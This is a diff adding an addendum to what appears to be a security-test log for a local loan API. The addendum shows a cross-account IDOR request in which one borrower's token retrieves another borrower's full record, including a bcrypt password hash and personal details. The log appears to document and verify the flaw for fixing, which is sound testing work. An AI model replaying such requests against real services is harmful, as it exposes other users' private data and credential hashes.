@@ -13,3 +13,17 @@ HTTP/1.1 200 OK
 === 4. Broken Function Level Access - Manager Lookup as CUSTOMER (/api/v1/manager/2) ===
 HTTP/1.1 200 OK
 {"data":[{"manager_id":2,"user_id":9}]}
+
+================================================================================
+ADDENDUM: Two-Borrower Cross-Account IDOR Verification (Borrower A -> Borrower B)
+================================================================================
+Request (Borrower A token, user_id = 39, querying Borrower B user_id = 40):
+GET /api/v1/user/40 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <BORROWER_A_JWT_USER_ID_39>
+
+Response:
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+
+{"data":[{"user_id":40,"username":"borrower_b","password":"$2b$10$ZWPwmOkw88QmdxfimnTLIOFbpN8/E1/v08dck7gF2BmwBRVoyGmQq","fullname":"Borrower B","type":"CUSTOMER","gender":"FEMALE","dob":"1999-08-20T05:00:00.000Z","address":"Kandy","email":"borrower_b@example.com","contact_no":"0722222222"}]}
